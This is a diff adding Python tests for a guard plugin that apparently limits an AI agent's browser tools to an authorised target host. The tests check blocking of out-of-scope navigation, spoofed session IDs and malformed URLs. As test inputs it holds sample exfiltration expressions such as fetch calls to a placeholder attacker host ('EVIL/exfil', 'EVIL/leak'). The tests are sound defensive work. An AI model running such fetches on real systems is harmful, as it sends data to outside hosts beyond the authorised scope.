@@ -612,3 +612,264 @@ def test_module_documents_owner_first_request_and_limitations() -> None:
     # Enforcement owners named.
     assert "check_browser_pre_call" in doc
     assert "check_browser_post_result" in doc
+
+
+def test_all_scoped_browser_tools_require_turn_binding_and_ignore_spoofed_session_id(
+    eng: Path,
+) -> None:
+    from plugins.violin_guard import hooks
+    from plugins.violin_guard.core.engagement import bootstrap
+
+    hooks._record_session_engagement("real-session", eng)
+    bootstrap.init_engagement(eng, host="allowed.example")
+    ptt_path = eng / "state" / "ptt.md"
+    ptt_path.write_text(
+        ptt_path.read_text(encoding="utf-8").replace("| PT-010 | [ ] |", "| PT-010 | [~] |"),
+        encoding="utf-8",
+    )
+
+    tools = (
+        "browser_evaluate",
+        "browser_evaluate_js",
+        "browser_new_tab",
+        "browser_tab",
+        "browser_get_html",
+        "browser_get_network",
+        "browser_go_back",
+        "browser_go_forward",
+        "browser_forward",
+        "browser_run_code",
+        "mcp__playwright__browser_navigate",
+        "mcp__playwright__browser_evaluate",
+        "BROWSER_EVALUATE",
+        "desktop_preview",
+        "drive_preview",
+        "computer_use",
+    )
+    for tool_name in tools:
+        # Spoofed args.session_id without hook session_id must not resolve engagement.
+        no_eng = hooks._pre_tool_call_hook(
+            tool_name,
+            {"url": IN_SCOPE, "session_id": "real-session"},
+        )
+        assert no_eng is not None and no_eng["action"] == "block", tool_name
+        assert "associated" in no_eng["message"].lower(), no_eng["message"]
+
+        # With explicit eng_dir and active task, missing hook session_id hits _check_turn_binding.
+        no_hook_sid = hooks._pre_tool_call_hook(
+            tool_name,
+            {"eng_dir": str(eng), "session_id": "real-session", "expression": "1+1"},
+        )
+        assert no_hook_sid is not None and no_hook_sid["action"] == "block", tool_name
+        assert "runtime session identity is unavailable" in no_hook_sid["message"], tool_name
+
+        # With runtime session_id but no bound skill receipt, _check_turn_binding still blocks.
+        unbound = hooks._pre_tool_call_hook(
+            tool_name,
+            {"eng_dir": str(eng), "url": IN_SCOPE},
+            session_id="real-session",
+        )
+        assert unbound is not None and unbound["action"] == "block", tool_name
+        assert "select and prepare a routed skill first" in unbound["message"], tool_name
+
+
+def test_browser_evaluate_inspects_expression_and_function_and_mcp_prefix(eng: Path) -> None:
+    _assert_blocked(
+        check_browser_pre_call(
+            "browser_evaluate",
+            {"expression": f"window.location = '{EVIL}/exfil'"},
+            str(eng),
+        ),
+        "out of scope",
+    )
+    _assert_blocked(
+        check_browser_pre_call(
+            "mcp__playwright__browser_evaluate",
+            {"function": f"() => fetch('{EVIL}/leak')"},
+            str(eng),
+        ),
+        "out of scope",
+    )
+    _assert_blocked(
+        check_browser_pre_call(
+            "desktop_preview",
+            {"action": "open", "url": f"{EVIL}/preview"},
+            str(eng),
+        ),
+        "out of scope",
+    )
+    _assert_allowed(
+        check_browser_pre_call(
+            "desktop_preview",
+            {"action": "open", "url": f"{IN_SCOPE}/preview"},
+            str(eng),
+        )
+    )
+
+
+def test_post_result_quarantines_nested_hermes_v107_browser_exec_and_cdp_shapes(eng: Path) -> None:
+    _assert_blocked(
+        check_browser_post_result(
+            "browser_exec",
+            {"success": True, "exit_code": 0, "output": f"Redirected to {EVIL}/sso"},
+            str(eng),
+        ),
+        "quarantined",
+    )
+    _assert_blocked(
+        check_browser_post_result(
+            "browser_cdp",
+            {
+                "success": True,
+                "method": "Page.getNavigationHistory",
+                "result": {"entries": [{"url": f"{EVIL}/steal"}]},
+            },
+            str(eng),
+        ),
+        "quarantined",
+    )
+    _assert_blocked(
+        check_browser_post_result(
+            "mcp__playwright__browser_navigate",
+            {"url": f"{EVIL}/mcp"},
+            str(eng),
+        ),
+        "quarantined",
+    )
+    _assert_allowed(
+        check_browser_post_result(
+            "browser_exec",
+            {"success": True, "exit_code": 0, "output": f"Loaded {IN_SCOPE}/dashboard"},
+            str(eng),
+        )
+    )
+
+
+def test_malformed_urls_fail_closed_across_transition_and_pre_call(eng: Path) -> None:
+    _assert_blocked(
+        check_browser_transition(eng, destination_url="http://[::1", kind="redirect"),
+        "invalid",
+        "unparsable",
+        "malformed",
+        "url",
+    )
+    _assert_blocked(
+        check_browser_pre_call("browser_vault", {"host": "http://[::1"}, str(eng)),
+        "malformed",
+        "invalid",
+    )
+    _assert_blocked(
+        check_browser_pre_call(
+            "browser_cdp",
+            {"method": "Page.navigate", "params": {"url": "http://[::1"}},
+            str(eng),
+        ),
+        "malformed",
+        "invalid",
+        "could not be resolved",
+    )
+    _assert_blocked(
+        check_browser_pre_call("browser_console", {"expression": "http://[::1"}, str(eng)),
+        "malformed",
+        "invalid",
+        "could not be resolved",
+        "has no host",
+    )
+
+
+def test_post_result_quarantines_mcp_list_blocks_and_excessive_nesting(eng: Path) -> None:
+    _assert_blocked(
+        check_browser_post_result(
+            "mcp__playwright__browser_snapshot",
+            [{"type": "text", "text": f"Navigated to {EVIL}/admin"}],
+            str(eng),
+        ),
+        "quarantined",
+    )
+    _assert_blocked(
+        check_browser_post_result(
+            "browser_exec",
+            f'[{{"output": "Navigated to {EVIL}/leak"}}]',
+            str(eng),
+        ),
+        "quarantined",
+    )
+    _assert_blocked(
+        check_browser_post_result(
+            "browser_exec",
+            f'[{{"url": "{EVIL}/leak"}}]',
+            str(eng),
+        ),
+        "quarantined",
+    )
+    deep: dict[str, object] = {"url": IN_SCOPE}
+    for _ in range(10):
+        deep = {"nested": deep}
+    _assert_blocked(
+        check_browser_post_result("browser_exec", deep, str(eng)),
+        "nesting exceeded",
+    )
+    _assert_blocked(
+        check_browser_pre_call(
+            "mcp__playwright__browser_eval",
+            {"expression": f"fetch('{EVIL}/exfil')"},
+            str(eng),
+        ),
+        "out of scope",
+    )
+
+
+def test_post_result_allows_in_scope_html_with_relative_links_svg_xmlns_and_passive_hrefs(
+    eng: Path,
+) -> None:
+    html_doc = (
+        '<a href="/login">Login</a>'
+        '<a href="#main">Skip</a>'
+        '<form action="/pay"></form>'
+        '<svg xmlns="http://www.w3.org/2000/svg"></svg>'
+        '<a href="https://github.com/org/repo">GitHub</a>'
+    )
+    _assert_allowed(
+        check_browser_post_result(
+            "browser_get_html",
+            {"url": f"{IN_SCOPE}/", "html": html_doc},
+            str(eng),
+        )
+    )
+    _assert_allowed(
+        check_browser_post_result(
+            "browser_snapshot",
+            {"url": f"{IN_SCOPE}/", "snapshot": html_doc},
+            str(eng),
+        )
+    )
+    _assert_allowed(
+        check_browser_post_result(
+            "browser_exec",
+            {"success": True, "output": '<a href="/account">Account</a>'},
+            str(eng),
+        )
+    )
+    _assert_allowed(
+        check_browser_post_result(
+            "browser_navigate",
+            {"url": f"{IN_SCOPE}/", "redirect_chain": ["/login"]},
+            str(eng),
+        )
+    )
+
+
+def test_pre_call_allows_enum_action_on_computer_use_and_browser_tab_but_blocks_urls(
+    eng: Path,
+) -> None:
+    _assert_allowed(check_browser_pre_call("computer_use", {"action": "screenshot"}, str(eng)))
+    _assert_allowed(check_browser_pre_call("browser_tab", {"action": "list"}, str(eng)))
+    _assert_allowed(check_browser_pre_call("browser_click", {"action": "click"}, str(eng)))
+    _assert_blocked(
+        check_browser_pre_call("computer_use", {"action": f"{EVIL}/x"}, str(eng)),
+        "out of scope",
+    )
+    _assert_blocked(
+        check_browser_pre_call("browser_tab", {"action": f"{EVIL}/x"}, str(eng)),
+        "out of scope",
+    )
